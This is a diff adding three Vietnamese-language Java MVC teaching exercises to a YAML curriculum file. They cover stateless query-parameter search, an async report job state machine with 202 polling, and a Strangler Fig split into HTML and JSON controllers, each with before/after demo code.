+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller lưu tiêu chí tìm kiếm vào HTTP Session ở lần tìm trước và lấy lại từ Session khi render View, thay vì coi **URL query parameters của request `GET` hiện tại** là nguồn chân lý duy nhất (Single Source of Truth).
+          - **Kịch bản gây lệch giao diện:** Người dùng trước đó tìm `?category=books&maxPrice=200`. Sau đó bấm link hoặc nút Back sang `/products?category=laptops` -> Controller truy vấn danh sách `laptops` nhưng View lại đọc `category=books` từ Session để điền vào ô dropdown, khiến người dùng thấy tiêu đề "Danh mục: Sách" bên trên danh sách Laptop!
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcStatelessQueryParamSearchDemo {
+
+              record SearchCriteria(String category, int maxPrice) {}
+              record Product(String name, String category, int price) {}
+              record SearchViewModel(SearchCriteria activeFilter, List<Product> results) {}
+
+              // ===== BEFORE: Doc/luu bo loc trong Session -> lech voi URL hien tai =====
+              static class SessionPollutedSearchController {
+                  private final Map<String, SearchCriteria> sessionStore = new HashMap<>();
+                  private final List<Product> catalog;
+
+                  SessionPollutedSearchController(List<Product> catalog) { this.catalog = catalog; }
+
+                  SearchViewModel search(String sessionId, Map<String, String> queryParams) {
+                      SearchCriteria current = new SearchCriteria(
+                              queryParams.getOrDefault("category", "all"),
+                              Integer.parseInt(queryParams.getOrDefault("maxPrice", "9999"))
+                      );
+                      // Bug: View lai doc filter cu trong session neu session da co san hoac cap nhat lech!
+                      SearchCriteria staleFilterForView = sessionStore.getOrDefault(sessionId, current);
+                      sessionStore.putIfAbsent(sessionId, current);
+                      List<Product> items = catalog.stream()
+                              .filter(p -> current.category().equals("all") || p.category().equals(current.category()))
+                              .filter(p -> p.price() <= current.maxPrice())
+                              .toList();
+                      return new SearchViewModel(staleFilterForView, items); // View khong khop ket qua!
+                  }
+              }
+
+              // ===== AFTER: GET stateless - URL query params la nguon chan ly duy nhat cho ca Query & View =====
+              static class StatelessSearchController {
+                  private final List<Product> catalog;
+                  StatelessSearchController(List<Product> catalog) { this.catalog = catalog; }
+
+                  SearchViewModel search(Map<String, String> queryParams) {
+                      String category = queryParams.getOrDefault("category", "all");
+                      int maxPrice = Integer.parseInt(queryParams.getOrDefault("maxPrice", "9999"));
+                      SearchCriteria boundCriteria = new SearchCriteria(category, maxPrice);
+
+                      List<Product> items = catalog.stream()
+                              .filter(p -> boundCriteria.category().equals("all")
+                                      || p.category().equals(boundCriteria.category()))
+                              .filter(p -> p.price() <= boundCriteria.maxPrice())
+                              .toList();
+                      // Truyen chinh boundCriteria tu URL vao Model cho View render o input/dropdown
+                      return new SearchViewModel(boundCriteria, items);
+                  }
+              }
+
+              public static void main(String[] args) {
+                  List<Product> catalog = List.of(
+                          new Product("Clean Code", "books", 40),
+                          new Product("ThinkPad", "laptops", 1200)
+                  );
+
+                  // Before: lan 1 tim books, lan 2 chuyen URL sang laptops nhung View van hien filter "books"
+                  SessionPollutedSearchController before = new SessionPollutedSearchController(catalog);
+                  before.search("S1", Map.of("category", "books", "maxPrice", "200"));
+                  SearchViewModel staleVm = before.search("S1", Map.of("category", "laptops"));
+                  if (!"books".equals(staleVm.activeFilter().category())
+                          || !"ThinkPad".equals(staleVm.results().getFirst().name())) {
+                      throw new AssertionError("Before should demonstrate View/Result desync");
+                  }
+
+                  // After: moi GET phan anh dung query param tren URL
+                  StatelessSearchController after = new StatelessSearchController(catalog);
+                  SearchViewModel vm1 = after.search(Map.of("category", "books", "maxPrice", "200"));
+                  SearchViewModel vm2 = after.search(Map.of("category", "laptops"));
+
+                  if (!"books".equals(vm1.activeFilter().category()) || vm1.results().size() != 1) {
+                      throw new AssertionError("Search 1 mismatch: " + vm1);
+                  }
+                  if (!"laptops".equals(vm2.activeFilter().category())
+                          || vm2.activeFilter().maxPrice() != 9999
+                          || !"ThinkPad".equals(vm2.results().getFirst().name())) {
+                      throw new AssertionError("Search 2 did not reflect URL state: " + vm2);
+                  }
+                  System.out.println("After PASS: View filter=" + vm2.activeFilter()
+                          + " matches results=" + vm2.results());
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcStatelessQueryParamSearchDemo.java && java MvcStatelessQueryParamSearchDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử chia sẻ link `/products?category=books&maxPrice=50` sang một phiên trình duyệt ẩn danh (không có session trước đó) để xác nhận `StatelessSearchController` trả ra kết quả và ô filter giống hệt 100%.
+            2. Thử truyền `?maxPrice=abc` để kiểm chứng Controller bắt `NumberFormatException`/lỗi binding rồi trả lỗi validation nhẹ nhàng kèm giá trị hợp lệ mặc định thay vì HTTP 500.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một Controller gọi service bất đồng bộ để tạo báo cáo và trả View 'báo cáo hoàn tất' ngay sau khi nhận Future; khi khách tải file, dữ liệu còn đang xử lý nên nhận tệp trống. Người học cần xác định thời điểm mô hình trạng thái nghiệp vụ thay đổi và cách Controller biểu diễn trạng thái tiến trình cho View."
+        resolve: "Chuyển sang luồng xử lý tác vụ bất đồng bộ có theo dõi trạng thái: Service tạo bản ghi công việc với trạng thái khởi tạo PENDING/PROCESSING và trả về jobId ngay, chỉ cập nhật sang COMPLETED kèm đường dẫn tệp sau khi Future/tiến trình nền ghi xong hoàn toàn. Controller trả View trạng thái đang xử lý (hoặc HTTP 202 kèm liên kết kiểm tra tiến trình) và chỉ hiển thị nút tải xuống trên View khi truy vấn Model thấy trạng thái đã hoàn tất."
+        knowledge: "Việc khởi tạo một lời gọi bất đồng bộ (Future/CompletableFuture) chỉ đánh dấu tác vụ đã được tiếp nhận vào hàng đợi, không đồng nghĩa trạng thái nghiệp vụ của Model đã hoàn thành. Controller phải phản ánh trung thực máy trạng thái (state machine) của tác vụ nền sang View (Pending -> Processing -> Completed/Failed) thay vì giả định thành công tức thời."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller đánh đồng sự kiện **"đã nộp tác vụ bất đồng bộ vào Executor/Queue"** với trạng thái **"báo cáo đã xuất xong"**. Ngay sau `executor.submit(...)`, Controller render ngay View `"report/completed"` với link tải file dù worker nền vẫn đang chạy.
+          - **Kịch bản lỗi runtime:** Báo cáo mất `150ms` để tổng hợp; Controller trả về sau `2ms` cùng nút Download -> khách bấm tải ở `t = 10ms` nhận về tệp `0 byte` hoặc lỗi `FileNotFoundException`.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+          import java.util.concurrent.*;
+
+          public class MvcAsyncJobStateMachineDemo {
+
+              enum JobStatus { PENDING, PROCESSING, COMPLETED, FAILED }
+              record ReportJob(String jobId, JobStatus status, String fileContent) {}
+              record HttpViewResponse(int httpStatus, String viewName, JobStatus jobStatus, String downloadUrl) {}
+
+              // ===== BEFORE: Tra View 'hoan tat' ngay khi moi submit Future =====
+              static HttpViewResponse legacyRequestReport(ExecutorService pool, Map<String, String> files, String id) {
+                  pool.submit(() -> {
+                      try { Thread.sleep(80); } catch (InterruptedException ignored) {}
+                      files.put(id, "ROW1,ROW2");
+                  });
+                  // Sai: gia dinh Future da xong -> tra 200 completed va downloadUrl ngay!
+                  return new HttpViewResponse(200, "report/completed", JobStatus.COMPLETED, "/reports/" + id + "/download");
+              }
+
+              // ===== AFTER: State Machine (PENDING -> PROCESSING -> COMPLETED) + 202 Accepted =====
+              static class AsyncReportController {
+                  private final Map<String, ReportJob> jobRepo = new ConcurrentHashMap<>();
+                  private final ExecutorService pool;
+
+                  AsyncReportController(ExecutorService pool) { this.pool = pool; }
+
+                  HttpViewResponse startExport(String jobId) {
+                      jobRepo.put(jobId, new ReportJob(jobId, JobStatus.PENDING, null));
+                      pool.submit(() -> {
+                          jobRepo.put(jobId, new ReportJob(jobId, JobStatus.PROCESSING, null));
+                          try {
+                              Thread.sleep(60); // Gia lap xuat bao cao nang
+                              jobRepo.put(jobId, new ReportJob(jobId, JobStatus.COMPLETED, "ID,TOTAL\n1,500"));
+                          } catch (Exception ex) {
+                              jobRepo.put(jobId, new ReportJob(jobId, JobStatus.FAILED, null));
+                          }
+                      });
+                      // 202 Accepted: Bao cao dang xu ly, chua co link download
+                      return new HttpViewResponse(202, "report/processing", JobStatus.PENDING, null);
+                  }
+
+                  HttpViewResponse pollStatus(String jobId) {
+                      ReportJob job = jobRepo.get(jobId);
+                      if (job == null) return new HttpViewResponse(404, "error/not-found", null, null);
+                      if (job.status() == JobStatus.COMPLETED) {
+                          return new HttpViewResponse(200, "report/completed", JobStatus.COMPLETED,
+                                  "/reports/" + jobId + "/download");
+                      }
+                      if (job.status() == JobStatus.FAILED) {
+                          return new HttpViewResponse(200, "report/failed", JobStatus.FAILED, null);
+                      }
+                      return new HttpViewResponse(200, "report/processing", job.status(), null);
+                  }
+
+                  String downloadFile(String jobId) {
+                      ReportJob job = jobRepo.get(jobId);
+                      if (job == null || job.status() != JobStatus.COMPLETED) {
+                          throw new IllegalStateException("Report is not ready for download: "
+                                  + (job == null ? "MISSING" : job.status()));
+                      }
+                      return job.fileContent();
+                  }
+              }
+
+              public static void main(String[] args) throws Exception {
+                  ExecutorService pool = Executors.newSingleThreadExecutor();
+                  try {
+                      // Before: luc tai file o t=10ms thi file rong (null)
+                      Map<String, String> legacyFiles = new ConcurrentHashMap<>();
+                      HttpViewResponse lie = legacyRequestReport(pool, legacyFiles, "R0");
+                      if ("report/completed".equals(lie.viewName()) && legacyFiles.get("R0") == null) {
+                          System.out.println("Before lied 'completed' while file was still null!");
+                      }
+                      Thread.sleep(100);
+
+                      // After: tra 202 processing -> chan download som -> chi mo download khi COMPLETED
+                      AsyncReportController after = new AsyncReportController(pool);
+                      HttpViewResponse accepted = after.startExport("R1");
+                      if (accepted.httpStatus() != 202 || accepted.downloadUrl() != null) {
+                          throw new AssertionError("Expected 202 without downloadUrl: " + accepted);
+                      }
+
+                      boolean blockedEarlyDownload = false;
+                      try {
+                          after.downloadFile("R1");
+                      } catch (IllegalStateException ex) {
+                          blockedEarlyDownload = true;
+                      }
+                      if (!blockedEarlyDownload) throw new AssertionError("Early download must be blocked!");
+
+                      // Poll den khi COMPLETED
+                      HttpViewResponse polled = accepted;
+                      for (int i = 0; i < 20; i++) {
+                          polled = after.pollStatus("R1");
+                          if (polled.jobStatus() == JobStatus.COMPLETED) break;
+                          Thread.sleep(20);
+                      }
+                      if (polled.jobStatus() != JobStatus.COMPLETED || polled.downloadUrl() == null) {
+                          throw new AssertionError("Job never reached COMPLETED: " + polled);
+                      }
+                      String content = after.downloadFile("R1");
+                      if (!content.contains("ID,TOTAL")) {
+                          throw new AssertionError("Downloaded content invalid: " + content);
+                      }
+                      System.out.println("After PASS: 202 -> polling -> COMPLETED -> downloaded:\n" + content);
+                  } finally {
+                      pool.shutdownNow();
+                  }
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcAsyncJobStateMachineDemo.java && java MvcAsyncJobStateMachineDemo
+            ```
+          - **Case biên tự thử:**
+            1. Giả lập worker nền ném ngoại lệ giữa chừng để kiểm tra máy trạng thái chuyển sang `FAILED` và View hiển thị màn hình `"report/failed"` kèm nút thử lại thay vì treo `"processing"` vĩnh viễn.
+            2. Gắn kiểm tra quyền sở hữu `job.ownerId().equals(currentUser)` ngay trong `pollStatus` và `downloadFile` để tránh lộ báo cáo của người khác qua đoán `jobId`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một dự án Java nâng cấp từ trang server-rendered sang giao diện web gọi JSON API nhưng vẫn trộn logic tạo template, kiểm tra quyền và chuyển đổi DTO trong các controller cũ; một thay đổi nhỏ làm hỏng cả trang HTML lẫn API. Nhóm cần phân tích ranh giới của Model, View và Controller để chuyển đổi từng phần mà vẫn giữ hợp đồng với người dùng hiện tại."
+        resolve: "Áp dụng chiến lược tái cấu trúc từng bước (Strangler Fig): trước tiên tách toàn bộ kiểm tra quyền, nghiệp vụ và truy xuất dữ liệu ra khỏi controller cũ để gom vào tầng Service/Domain ổn định dùng chung. Sau đó tách hai lớp adapter Controller độc lập: giữ nguyên Controller cũ trả View HTML cho các luồng chưa di trú để bảo toàn hợp đồng hiện tại, và xây dựng bộ @RestController mới chỉ phụ trách nhận/trả JSON DTO cho giao diện mới, dần thay thế từng màn hình một cách an toàn."
+        knowledge: "Trong quá trình hiện đại hóa hệ thống MVC, giá trị bền vững nằm ở tầng Model/Service độc lập với cơ chế trình bày. Tách biệt lớp biên giao tiếp (HTML Controller và JSON API Controller) khỏi lõi nghiệp vụ cho phép hai kiến trúc View (server-side template và giao diện gọi API) cùng tồn tại song song trên một Model thống nhất mà không gây hồi quy cho người dùng hiện hữu."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Hệ thống nâng cấp giao diện SPA/JSON ngay trên Controller cũ vốn đang ôm cả kiểm tra quyền, luật tính toán, truy vấn DB và dựng chuỗi HTML. Khi sửa cấu trúc cho JSON API hoặc tái cấu trúc dữ liệu, các màn hình HTML chưa di trú bị gãy theo.
+          - **Hậu quả thực tế:** Không thể di trú từng màn hình (incremental migration); sửa 1 điểm ở endpoint `/profile` cho SPA làm hỏng trang server-rendered đang phục vụ người dùng hiện hữu.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After Strangler Fig):**
+          ```java
+          import java.util.*;
+
+          public class MvcStranglerDualAdapterDemo {
+
+              record Actor(String userId, boolean admin) {}
+              record ProfileModel(String userId, String fullName, String tier) {}
+              record HttpResult(int status, String contentType, String body) {}
+
+              static class ForbiddenException extends RuntimeException {}
+
+              // ===== BEFORE: 1 Controller cu tron quyen + nghiep vu + HTML/JSON =====
+              static class MonolithLegacyController {
+                  HttpResult handleProfile(Actor actor, String targetId, boolean asJson) {
+                      if (!actor.admin() && !actor.userId().equals(targetId)) {
+                          return new HttpResult(403, "text/html", "<h1>Forbidden</h1>"); // JSON client bi vo!
+                      }
+                      ProfileModel p = new ProfileModel(targetId, "Nguyen An", "GOLD");
+                      if (asJson) {
+                          return new HttpResult(200, "application/json", "{\"name\":\"" + p.fullName() + "\"}");
+                      }
+                      return new HttpResult(200, "text/html", "<h1>" + p.fullName() + "</h1>");
+                  }
+              }
+
+              // ===== AFTER (Strangler Fig): Rut loi Model/Service dung chung -> 2 Adapter doc lap =====
+              static class SharedProfileService {
+                  private final Map<String, ProfileModel> store;
+                  SharedProfileService(Map<String, ProfileModel> store) { this.store = store; }
+
+                  ProfileModel loadProfile(Actor actor, String targetId) {
+                      if (!actor.admin() && !actor.userId().equals(targetId)) {
+                          throw new ForbiddenException();
+                      }
+                      return store.get(targetId);
+                  }
+              }
+
+              // Adapter 1: Giu nguyen hop dong HTML cho cac trang cu chua di tru
+              static class LegacyHtmlProfileController {
+                  private final SharedProfileService service;
+                  LegacyHtmlProfileController(SharedProfileService service) { this.service = service; }
+
+                  HttpResult renderProfilePage(Actor actor, String targetId) {
+                      try {
+                          ProfileModel m = service.loadProfile(actor, targetId);
+                          return new HttpResult(200, "text/html",
+                                  "<html><h1>" + m.fullName() + " (" + m.tier() + ")</h1></html>");
+                      } catch (ForbiddenException ex) {
+                          return new HttpResult(403, "text/html", "<html><h1>403 Forbidden</h1></html>");
+                      }
+                  }
+              }
+
+              // Adapter 2: RestController moi cho SPA, tien hoa doc lap JSON contract
+              static class ModernJsonProfileController {
+                  private final SharedProfileService service;
+                  ModernJsonProfileController(SharedProfileService service) { this.service = service; }
+
+                  HttpResult getProfileApi(Actor actor, String targetId) {
+                      try {
+                          ProfileModel m = service.loadProfile(actor, targetId);
+                          String json = "{\"userId\":\"" + m.userId() + "\",\"fullName\":\""
+                                  + m.fullName() + "\",\"tier\":\"" + m.tier() + "\"}";
+                          return new HttpResult(200, "application/json", json);
+                      } catch (ForbiddenException ex) {
+                          return new HttpResult(403, "application/json", "{\"error\":\"FORBIDDEN\"}");
+                      }
+                  }
+              }
+
+              public static void main(String[] args) {
+                  Map<String, ProfileModel> db = Map.of("u1", new ProfileModel("u1", "Nguyen An", "GOLD"));
+                  SharedProfileService sharedCore = new SharedProfileService(db);
+
+                  LegacyHtmlProfileController htmlCtrl = new LegacyHtmlProfileController(sharedCore);
+                  ModernJsonProfileController apiCtrl = new ModernJsonProfileController(sharedCore);
+
+                  Actor owner = new Actor("u1", false);
+                  Actor stranger = new Actor("u2", false);
+
+                  // 1. Ca hai kenh song song dung chung 1 quy tac quyen va du lieu tu SharedProfileService
+                  HttpResult htmlOk = htmlCtrl.renderProfilePage(owner, "u1");
+                  HttpResult jsonOk = apiCtrl.getProfileApi(owner, "u1");
+                  if (!htmlOk.contentType().equals("text/html") || !jsonOk.contentType().equals("application/json")) {
+                      throw new AssertionError("Channel response types mismatched");
+                  }
+
+                  // 2. Loi 403 tra dung dinh dang hop dong rieng cua tung kenh (HTML vs JSON)
+                  HttpResult htmlDenied = htmlCtrl.renderProfilePage(stranger, "u1");
+                  HttpResult jsonDenied = apiCtrl.getProfileApi(stranger, "u1");
+                  if (htmlDenied.status() != 403 || !htmlDenied.body().contains("<html>")
+                          || jsonDenied.status() != 403 || !jsonDenied.body().contains("\"FORBIDDEN\"")) {
+                      throw new AssertionError("Error contract leaked across channels!");
+                  }
+                  System.out.println("After PASS: Legacy HTML & Modern JSON coexist cleanly on SharedProfileService.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcStranglerDualAdapterDemo.java && java MvcStranglerDualAdapterDemo
+            ```
+          - **Case biên tự thử:**
+            1. Đổi cấu trúc JSON của `ModernJsonProfileController` (ví dụ đổi `"fullName"` thành `"displayName"` theo yêu cầu SPA mới) và xác nhận `LegacyHtmlProfileController` không bị ảnh hưởng hay cần sửa dòng nào.
+            2. Khi một màn hình hoàn tất di trú sang SPA, chỉ cần gỡ bỏ phương thức/controller HTML tương ứng mà tầng `SharedProfileService` vẫn giữ nguyên.
+        readmeRelated:
+          anchorList: []
